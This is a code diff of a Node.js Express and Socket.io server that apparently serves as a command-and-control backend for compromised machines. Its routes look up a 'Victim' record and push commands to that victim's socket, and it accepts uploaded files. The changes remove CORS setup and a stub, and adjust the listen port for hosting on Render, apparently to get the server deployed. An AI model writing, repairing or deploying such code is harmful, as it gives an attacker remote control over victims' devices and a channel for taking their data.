@@ -44,10 +44,6 @@ const upload = multer({ storage });
 app.use(express.json());
 app.use('/uploads', express.static('uploads'));
 
-//Front & Backend Communication 
-const cors = require('cors');
-app.use(cors());
-
 // Routes
 app.post('/upload', upload.single('file'), async (req, res) => {
   if (!req.file) return res.status(400).send('No file uploaded');
@@ -78,11 +74,6 @@ app.post('/commands/:id', async (req, res) => {
   
   const victim = await Victim.findById(id);
   if (!victim) return res.status(404).send('Victim not found');
-
-  // Add to pinned commands if requested (simplified logic)
-  if (command === 'pin') {
-     // Logic to pin specific command would go here based on frontend request
-  }
 
   // Emit to specific client
   io.to(victim.socketId).emit('receive-command', command);
@@ -129,5 +120,8 @@ io.on('connection', (socket) => {
   });
 });
 
+// THIS IS THE FIX: Listen on the PORT Render provides (e.g., 10000)
 const PORT = process.env.PORT || 3000;
-server.listen(PORT, () => console.log(`Server running on port ${PORT}`));
+server.listen(PORT, () => {
+  console.log(`Server running on port ${PORT}`);
+});
